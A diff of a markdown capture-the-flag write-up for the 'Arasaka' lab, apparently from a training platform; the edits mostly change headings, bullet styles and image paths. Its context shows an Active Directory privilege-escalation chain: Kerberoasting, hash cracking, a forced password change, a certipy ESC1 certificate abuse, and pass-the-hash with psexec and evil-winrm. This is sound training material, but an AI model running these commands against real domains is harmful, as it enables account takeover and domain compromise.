@@ -1,18 +1,20 @@
-# **Scenario**
+# Arasaka
+
+## **Scenario**
 
 You are a member of the Hack Smarter Red Team. This penetration test will operate under an assumed breach scenario, starting with valid credentials for a standard domain user, `faraday`.
 
 The primary goal is to simulate a realistic attack, identifying and exploiting vulnerabilities to escalate privileges from a standard user to a Domain Administrator.
 
-## Starting Credentials
+### Starting Credentials
 
 ```
 faraday:hacksmarter123
 ```
 
-# Enumeration
+## Enumeration
 
-## Rustscan :
+### Rustscan :
 
 ```
 rustscan -a dc01.hacksmarter.local -- -sC -sV -Pn
@@ -369,18 +371,18 @@ Domain : `hacksmarter.local`
 
 Computer Name : `DC01`
 
-Services : `DNS , Keberos , SMB , RPC , RDP , LDAP ,  LDAPS`
+Services : `DNS , Keberos , SMB , RPC , RDP , LDAP , LDAPS`
 
-- FIrst generate hosts file
+* FIrst generate hosts file
 
 ```
 └─# nxc smb 10.0.20.73 --generate-hosts-file hosts.txt
 SMB         10.0.20.73      445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:hacksmarter.local) (signing:True) (SMBv1:None) (Null Auth:True)
 ```
 
-## Kerberos
+### Kerberos
 
-### Kerberoasting
+#### Kerberoasting
 
 ```
 impacket-GetUserSPNs hacksmarter.local/faraday:hacksmarter123 -dc-ip 10.0.20.73 -request
@@ -398,7 +400,7 @@ AI/blackwall.hacksmarter.local  alt.svc            2025-09-21 20:37:42.894050  <
 $krb5tgs$23$*alt.svc$HACKSMARTER.LOCAL$hacksmarter.local/alt.svc*<REDACTED>
 ```
 
-### Cracking
+#### Cracking
 
 ```
 hashcat -m 13100 krb_hash.txt /usr/share/wordlists/rockyou.txt -O
@@ -472,7 +474,7 @@ Started: Wed Dec  2 14:49:29 2026
 Stopped: Wed Dec  2 14:49:34 2026
 ```
 
-## SMB
+### SMB
 
 ```
 └─# smbmap -u faraday -p hacksmarter123 -H dc01.hacksmarter.local -r
@@ -544,11 +546,11 @@ SMBMap - Samba Share Enumerator v1.10.7 | Shawn Evans - ShawnDEvans@gmail.com
 [*] Closed 1 connections
 ```
 
-- No interesting `shares` nor `files` found!
+* No interesting `shares` nor `files` found!
 
-# Bloodhound
+## Bloodhound
 
-## Collection
+### Collection
 
 ```
 bloodhound-python -d hacksmarter.local -u alt.svc -p <REDACTED> -ns 10.0.20.73 -c all
@@ -575,24 +577,24 @@ INFO: Querying computer: DC01.hacksmarter.local
 INFO: Done in 01M 01S
 ```
 
-## Analysis
+### Analysis
 
-- We see that our pwned user `alt.svc` has `generic write` perms over the user `yorinobu`
+* We see that our pwned user `alt.svc` has `generic write` perms over the user `yorinobu`
 
-![alt.svc has genericall perms over yorinobu](Arasaka/image.png)
+![alt.svc has genericall perms over yorinobu](<../.gitbook/assets/image (6).png>)
 
-### BloodyAD
+#### BloodyAD
 
 ```
 └─# bloodyad --host 10.0.20.73 -d hacksmarter.local -u alt.svc -p <REDACTED> set password yorinobu password
 [+] Password changed successfully!
 ```
 
-- Now go to `bloodhound` and check about the user `yorinobu`
+* Now go to `bloodhound` and check about the user `yorinobu`
 
-![yorinobu has generic all perms over soulkiller.svc](Arasaka/image%201.png)
+![yorinobu has generic all perms over soulkiller.svc](<../.gitbook/assets/image 1 (6).png>)
 
-- For this we could use bloodyad again but idk why it didn’t work for me so i have done targetedKerberoast
+* For this we could use bloodyad again but idk why it didn’t work for me so i have done targetedKerberoast
 
 [https://github.com/ShutdownRepo/targetedKerberoast](https://github.com/ShutdownRepo/targetedKerberoast)
 
@@ -608,9 +610,9 @@ python3 targetedKerberoast.py -d hacksmarter.local -u yorinobu -p password --req
 Soulkiller.svc:<REDACTED>
 ```
 
-# Escalation
+## Escalation
 
-## CertipyAD - ESC 01
+### CertipyAD - ESC 01
 
 ```
 certipy-ad find -u soulkiller.svc@hacksmarter.local -dc-ip 10.0.20.73 -vulnerable
@@ -834,15 +836,15 @@ Certificate Templates
 [*] Wrote JSON output to 'stdout'
 ```
 
-- We see that we `esc 01` vuln with our pwned user `soulkiller.svc` has enrollment rights over that template
+* We see that we `esc 01` vuln with our pwned user `soulkiller.svc` has enrollment rights over that template
 
-CA Name :  `hacksmarter-DC01-CA`
+CA Name : `hacksmarter-DC01-CA`
 
 Template Name : `AI_Takeover`
 
-### Explotation
+#### Explotation
 
-- We request the `.pfx` file for the user `administrator`
+* We request the `.pfx` file for the user `administrator`
 
 ```
 certipy-ad req -u Soulkiller.svc@hacksmarter.local -p <REDACTED> -dc-ip 10.0.20.73 -ca hacksmarter-DC01-CA -template AI_Takeover -upn administrator@ha
@@ -864,7 +866,7 @@ Certipy v5.1.0 - by Oliver Lyak (ly4k)
 [*] Wrote certificate and private key to 'administrator.pfx'
 ```
 
-- Now we get the `NTLM` hash of the `administrator`
+* Now we get the `NTLM` hash of the `administrator`
 
 ```
 certipy-ad auth -pfx administrator.pfx -dc-ip 10.0.20.73
@@ -883,13 +885,13 @@ Certipy v5.1.0 - by Oliver Lyak (ly4k)
 [-] See the wiki for more information
 ```
 
-- But we get `password expired` error
-- so we look for another administrator for the DC
+* But we get `password expired` error
+* so we look for another administrator for the DC
 
-![All the domain admins in hacksmarter.local domain](Arasaka/image%202.png)
+![All the domain admins in hacksmarter.local domain](<../.gitbook/assets/image 2 (6).png>)
 
-- We find the user `the_emperor` as an adminstrator on DC
-- Now we request the `.pfx` file for the user `the_emperor`
+* We find the user `the_emperor` as an adminstrator on DC
+* Now we request the `.pfx` file for the user `the_emperor`
 
 ```
 certipy-ad req -u Soulkiller.svc@hacksmarter.local -p <REDACTED> -dc-ip 10.0.20.73 -ca hacksmarter-DC01-CA -template AI_Takeover -upn the_emperor@hacksmarter.local
@@ -909,7 +911,7 @@ Certipy v5.1.0 - by Oliver Lyak (ly4k)
 [*] Wrote certificate and private key to 'the_emperor.pfx'
 ```
 
-- Now we get the `NTLM` hash of the user `the_emperor`
+* Now we get the `NTLM` hash of the user `the_emperor`
 
 ```
 certipy-ad auth -pfx the_emperor.pfx -dc-ip 10.0.20.73
@@ -930,9 +932,9 @@ Certipy v5.1.0 - by Oliver Lyak (ly4k)
 [*] Got hash for 'the_emperor@hacksmarter.local': <REDACTED>
 ```
 
-# Shell as the_emeperor
+## Shell as the\_emeperor
 
-### Psexec
+#### Psexec
 
 ```
 impacket-psexec the_emperor@10.0.20.73 -hashes <REDACTED>
@@ -952,9 +954,9 @@ Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
 [-] Error performing the uninstallation, cleaning up
 ```
 
-- Since we have `AV` enabled on the DC we can’t get the shell using `psexec`
+* Since we have `AV` enabled on the DC we can’t get the shell using `psexec`
 
-## evil-winrm
+### evil-winrm
 
 ```
 evil-winrm -i 10.0.20.73 -u the_emperor -H <REDACTED>
